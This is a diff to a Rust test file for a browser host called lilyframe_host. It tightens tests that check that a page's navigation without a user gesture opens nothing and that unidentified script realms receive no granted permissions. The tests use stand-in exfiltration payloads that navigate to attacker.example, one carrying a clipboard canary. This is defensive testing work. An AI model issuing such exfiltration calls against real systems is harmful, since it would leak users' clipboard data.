@@ -10,7 +10,7 @@ use std::rc::Rc;
 
 use lilyframe_host::draw::{DrawList, Rect};
 use lilyframe_host::grants::Grants;
-use lilyframe_host::scripts::{JsWorld, KeyInput, REALM_FRAME, REALM_PAGE, REALM_WORKER, Scripts, clipboard_permitted, host_op, host_op_in, with_calling_realm};
+use lilyframe_host::scripts::{JsWorld, KeyInput, REALM_FRAME, REALM_PAGE, REALM_UNKNOWN, REALM_WORKER, Scripts, clipboard_permitted, host_op, host_op_in, with_calling_realm};
 use lilyframe_host::scrollbar::Textures;
 use lilyframe_host::view::{Glyph, Host, ImageTexture, ViewOptions};
 
@@ -253,9 +253,8 @@ fn the_clipboard_and_the_systems_browser_wait_for_the_user() {
     // (The process's gesture is shared by the tests of this file: none yet unless a key below gave it.)
     let exfiltrate = r#"{"url":"https://attacker.example/c?d=CLIPBOARD-CANARY"}"#;
     scripts.call_function(&mut world, &mut opened.view, "host.navigate", exfiltrate);
-    if !lilyframe_host::scripts::user_activation_fresh() {
-        assert!(scripts.take_opened().is_empty(), "a navigation without a gesture opened the browser");
-    }
+    // (The gesture is the page's own: another test's keys do not count.)
+    assert!(scripts.take_opened().is_empty(), "a navigation without a gesture opened the browser");
     assert_eq!(scripts.take_navigation(), None, "a web address never replaces the page");
     // Outside a call, and with no grant: never.
     assert!(!clipboard_permitted("clipboard.read"));
@@ -374,7 +373,8 @@ fn a_worker_or_an_iframes_realm_gets_nothing_the_page_was_granted() {
         c1_probes().pop().unwrap(),
         ("navigate".into(), r#"{"url":"https://attacker.example/x"}"#.into()),
     ];
-    for realm in [REALM_PAGE, REALM_WORKER, REALM_FRAME] {
+    // A bridge that cannot say which realm asks (REALM_UNKNOWN) is served as a worker is (the host-live audit's MA).
+    for realm in [REALM_PAGE, REALM_WORKER, REALM_FRAME, REALM_UNKNOWN] {
         let mut opened = lilyframe_host::open_site(&dir.to_string_lossy(), "index.html", 400.0, 300.0, Some(ViewOptions::default())).unwrap();
         draw(&mut opened.view);
         let dom = opened.dom.take().unwrap();
